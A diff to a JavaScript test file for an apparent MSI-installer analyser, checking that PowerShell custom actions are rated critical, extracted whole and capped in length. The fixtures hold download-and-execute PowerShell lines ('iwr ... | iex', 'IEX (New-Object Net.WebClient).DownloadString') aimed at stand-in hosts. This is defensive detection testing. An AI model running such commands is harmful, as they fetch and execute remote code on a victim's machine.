@@ -62,7 +62,9 @@ test('a WiX QuietExec action is rated for the command line its property holds', 
   ];
   const a = r._assessCustomAction(rows[1], { props: new Map(), binaries: new Map(), rows, helperCache: new Map() });
   assert.equal(a.severity, 'critical');
-  assert.match(a.note, /runs: powershell -nop/);
+  assert.equal(a.command, 'powershell -nop -c "iwr https://x.invalid/p.ps1 | iex"');
+  assert.equal(a.fact.runs, a.command);
+  assert.match(a.note, /Binary\.WixCA is not in the package/);
   assert.equal(r._assessCustomAction(rows[0], { props: new Map(), binaries: new Map(), rows, helperCache: new Map() }), null,
     'setting a property runs nothing');
 });
@@ -107,4 +109,35 @@ test('being an installer is not a verdict: no custom actions, no rating', () => 
   const f = r.analyzeForSecurity(ab(read('windows-installers/example.msi')), 'e.msi');
   assert.equal(f.risk, 'low');
   assert.ok(!f.externalRefs.some(x => ['high', 'critical'].includes(x.severity)));
+});
+
+test('a custom action\'s command line is whole: the indicator\'s value, the facts, its URLs; the count says what is not listed', () => {
+  const ctx2 = loadModules(
+    ['vendor/tldts.min.js', 'src/constants.js', 'src/util/url-normalize.js', 'src/ioc-extract.js', 'src/renderer-helpers.js',
+      'src/inner-files.js', 'src/renderers/ole-cfb-parser.js', 'src/renderers/msi-renderer.js'],
+    { expose: ['MsiRenderer', 'IOC'] },
+  );
+  const f = new ctx2.MsiRenderer().analyzeForSecurity(ab(read('windows-installers/script-custom-action.msi')), 'x.msi');
+  const all = (f.externalRefs || []).concat(f.interestingStrings || []);
+  const whole = '"[System64Folder]WindowsPowerShell\\v1.0\\powershell.exe" -NoProfile -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString(\'https://stage.example.invalid/update.ps1\')"';
+  const cl = all.filter(x => x.type === ctx2.IOC.COMMAND_LINE);
+  assert.ok(cl.some(x => x.url === whole), 'the command line as the value: ' + JSON.stringify(cl.map(x => x.url)));
+  for (const x of cl) assert.doesNotMatch(x.url, /CustomAction "|flags=\[|·/, 'no Loupe words in a value');
+  assert.ok(cl.some(x => /^CustomAction "RunPayload" · /.test(x.note || '')), 'Loupe\'s words are the note');
+  assert.ok(all.some(x => x.type === ctx2.IOC.URL && x.url === 'https://stage.example.invalid/update.ps1'), 'its URL');
+  assert.equal(f.msiCustomActions.find(a => a.action === 'RunPayload').runs, whole);
+  assert.equal(f.metadata.customActionCount, 5);
+  assert.equal(f.metadata.customActionsNotListed, '2 that set a property or a directory (they run nothing)');
+  // An action that runs no command line is a finding, not a Command Line.
+  assert.ok(all.some(x => x.type === 'Pattern' && /^CustomAction "Cleanup"/.test(x.url)));
+});
+
+test('hostile: a 10 MB custom-action command line is cut at the cap, and said', () => {
+  const big = 'powershell -c "iwr https://x.invalid/a | iex" ' + 'A'.repeat(10 * 1024 * 1024);
+  const t0 = Date.now();
+  const a = r._assessCustomAction({ Action: 'Big', Type: 0x22, Source: 'TempFolder', Target: big }, { props: new Map(), binaries: new Map(), rows: [], helperCache: new Map() });
+  assert.ok(Date.now() - t0 < 5000, 'time ' + (Date.now() - t0));
+  assert.equal(a.command.length, 64 * 1024);
+  assert.match(a.note, new RegExp('the command line is cut at 65,536 of ' + big.length.toLocaleString('en-US') + ' characters'));
+  assert.equal(a.severity, 'critical');
 });
